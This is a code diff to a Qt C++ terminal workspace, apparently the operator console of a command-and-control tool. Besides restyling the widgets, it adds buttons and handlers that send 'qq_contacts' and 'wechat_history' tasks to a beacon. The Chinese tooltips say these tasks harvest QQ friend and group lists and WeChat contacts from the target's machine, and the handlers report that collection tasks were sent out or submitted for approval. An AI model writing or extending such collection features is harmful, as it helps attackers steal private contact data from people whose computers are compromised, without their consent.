@@ -2,6 +2,7 @@
 
 #include "core/app_state.h"
 #include "net/transport_iface.h"
+#include "ui/theme/style_property.h"
 #include "ui/theme/svg_icon_provider.h"
 #include "ui/theme/theme_tokens.h"
 
@@ -14,6 +15,7 @@
 #include <QGuiApplication>
 #include <QHBoxLayout>
 #include <QInputMethodEvent>
+#include <QJsonDocument>
 #include <QJsonObject>
 #include <QKeyEvent>
 #include <QKeySequence>
@@ -34,6 +36,7 @@
 #include <QTextFragment>
 #include <QTimer>
 #include <QToolButton>
+#include <QUrl>
 #include <QVBoxLayout>
 
 #include <algorithm>
@@ -179,10 +182,26 @@ void TerminalWorkspace::setupUi() {
 
     m_beaconBadge = new QLabel(toolbar);
     m_beaconBadge->setObjectName(QStringLiteral("terminalBeaconBadge"));
-    m_beaconBadge->setStyleSheet(QStringLiteral(
-        "QLabel { background-color: #EFF6FF; border: 1px solid #BFDBFE; border-radius: 12px; "
-        "padding: 3px 10px; color: #1D4ED8; font-weight: 600; }"));
+    m_beaconBadge->setProperty("role", QStringLiteral("workspaceBadge"));
     tbLayout->addWidget(m_beaconBadge);
+
+    m_qqContactsBtn = new QPushButton(tr("获取 QQ 联系人"), toolbar);
+    m_qqContactsBtn->setObjectName(QStringLiteral("terminalQQContactsBtn"));
+    m_qqContactsBtn->setIcon(theme::svgIcon(QStringLiteral("profile"), theme::Tokens::textSecondary, 14));
+    m_qqContactsBtn->setIconSize(QSize(14, 14));
+    m_qqContactsBtn->setFixedHeight(30);
+    m_qqContactsBtn->setToolTip(tr("下发 qq_contacts 任务，读取目标本机已登录 QQ 的好友与群列表"));
+    connect(m_qqContactsBtn, &QPushButton::clicked, this, &TerminalWorkspace::collectQQContacts);
+    tbLayout->addWidget(m_qqContactsBtn);
+
+    m_wechatContactsBtn = new QPushButton(tr("获取微信联系人"), toolbar);
+    m_wechatContactsBtn->setObjectName(QStringLiteral("terminalWechatContactsBtn"));
+    m_wechatContactsBtn->setIcon(theme::svgIcon(QStringLiteral("profile"), theme::Tokens::textSecondary, 14));
+    m_wechatContactsBtn->setIconSize(QSize(14, 14));
+    m_wechatContactsBtn->setFixedHeight(30);
+    m_wechatContactsBtn->setToolTip(tr("下发 wechat_history 任务（filter=contacts），读取目标本机微信联系人"));
+    connect(m_wechatContactsBtn, &QPushButton::clicked, this, &TerminalWorkspace::collectWechatContacts);
+    tbLayout->addWidget(m_wechatContactsBtn);
 
     tbLayout->addStretch(1);
 
@@ -281,6 +300,7 @@ void TerminalWorkspace::setupUi() {
     consoleView->onCommittedText = [this](const QString& text) { insertInputText(text); };
     m_outputView = consoleView;
     m_outputView->setObjectName(QStringLiteral("terminalOutputView"));
+    m_outputView->setProperty("role", QStringLiteral("terminalOutput"));
     m_outputView->setReadOnly(true);
     m_outputView->setUndoRedoEnabled(false);
     m_outputView->setMaximumBlockCount(kMaxOutputBlocks);
@@ -377,8 +397,6 @@ void TerminalWorkspace::applyTheme() {
     const bool dark = (m_theme == TerminalTheme::DarkSlate);
     const QColor bg = dark ? theme::Tokens::terminalSlateBg : theme::Tokens::terminalPaperBg;
     const QColor fg = dark ? QColor(QStringLiteral("#E5E7EB")) : theme::Tokens::terminalPaperFg;
-    const QString border = dark ? QStringLiteral("#334155") : QStringLiteral("#E5E7EB");
-    const QString selBg = dark ? QStringLiteral("#334155") : QStringLiteral("#DBEAFE");
 
     if (m_themeToggleBtn) {
         const bool blocked = m_themeToggleBtn->blockSignals(true);
@@ -393,10 +411,11 @@ void TerminalWorkspace::applyTheme() {
         pal.setColor(QPalette::Text, fg);
         m_outputView->setPalette(pal);
 
-        m_outputView->setStyleSheet(QStringLiteral(
-            "QPlainTextEdit { background-color: %1; color: %2; border: 1px solid %3; "
-            "border-radius: 10px; padding: 10px 12px; selection-background-color: %4; selection-color: %2; }")
-                                        .arg(bg.name(), fg.name(), border, selBg));
+        // The QSS rules for QPlainTextEdit[role="terminalOutput"] key off the
+        // tone property, so switching themes only re-polishes this widget
+        // instead of recompiling a per-instance style sheet.
+        theme::setStyleProperty(m_outputView, "tone",
+                                dark ? QStringLiteral("slate") : QStringLiteral("paper"));
 
         // Re-tint already rendered non-stdout fragments to match the active theme.
         QTextDocument* doc = m_outputView->document();
@@ -663,6 +682,76 @@ void TerminalWorkspace::clearOutput() {
         renderInputLine();
         syncConsoleCursor();
     }
+}
+
+void TerminalWorkspace::collectQQContacts() {
+    if (!m_api || m_beacon.id.isEmpty()) {
+        return;
+    }
+    const QString encodedId = QString::fromLatin1(QUrl::toPercentEncoding(m_beacon.id));
+    QPointer<TerminalWorkspace> guard(this);
+    m_api->postJson(
+        QStringLiteral("/agents/%1/qq_contacts").arg(encodedId),
+        QJsonObject{{QStringLiteral("filter"), QStringLiteral("contacts")}},
+        [guard](const QByteArray& body, int status, const QString& err) {
+            if (!guard) {
+                return;
+            }
+            if (!err.isEmpty() || status < 200 || status >= 300) {
+                const QString reason = err.isEmpty() ? tr("HTTP %1").arg(status) : err;
+                guard->appendOutput(tr("[QQ 联系人] 下发失败: %1").arg(reason), QStringLiteral("error"));
+                return;
+            }
+            QJsonObject root = QJsonDocument::fromJson(body).object();
+            QJsonObject data = root.value(QStringLiteral("data")).toObject();
+            if (data.isEmpty()) {
+                data = root;
+            }
+            const QString taskId = data.value(QStringLiteral("task_id")).toVariant().toString();
+            const QString taskStatus = data.value(QStringLiteral("status")).toString();
+            if (taskStatus == QLatin1String("pending_approval")) {
+                guard->appendOutput(tr("[QQ 联系人] 已提交审批（任务 #%1）").arg(taskId),
+                                    QStringLiteral("success"));
+            } else {
+                guard->appendOutput(tr("[QQ 联系人] 已下发采集任务 #%1，等待目标回传...").arg(taskId),
+                                    QStringLiteral("success"));
+            }
+        });
+}
+
+void TerminalWorkspace::collectWechatContacts() {
+    if (!m_api || m_beacon.id.isEmpty()) {
+        return;
+    }
+    const QString encodedId = QString::fromLatin1(QUrl::toPercentEncoding(m_beacon.id));
+    QPointer<TerminalWorkspace> guard(this);
+    m_api->postJson(
+        QStringLiteral("/agents/%1/wechat_history").arg(encodedId),
+        QJsonObject{{QStringLiteral("filter"), QStringLiteral("contacts")}},
+        [guard](const QByteArray& body, int status, const QString& err) {
+            if (!guard) {
+                return;
+            }
+            if (!err.isEmpty() || status < 200 || status >= 300) {
+                const QString reason = err.isEmpty() ? tr("HTTP %1").arg(status) : err;
+                guard->appendOutput(tr("[微信联系人] 下发失败: %1").arg(reason), QStringLiteral("error"));
+                return;
+            }
+            QJsonObject root = QJsonDocument::fromJson(body).object();
+            QJsonObject data = root.value(QStringLiteral("data")).toObject();
+            if (data.isEmpty()) {
+                data = root;
+            }
+            const QString taskId = data.value(QStringLiteral("task_id")).toVariant().toString();
+            const QString taskStatus = data.value(QStringLiteral("status")).toString();
+            if (taskStatus == QLatin1String("pending_approval")) {
+                guard->appendOutput(tr("[微信联系人] 已提交审批（任务 #%1）").arg(taskId),
+                                    QStringLiteral("success"));
+            } else {
+                guard->appendOutput(tr("[微信联系人] 已下发采集任务 #%1，等待目标回传...").arg(taskId),
+                                    QStringLiteral("success"));
+            }
+        });
 }
 
 bool TerminalWorkspace::exportLogToFile(const QString& filePath, QString* errorOut) {
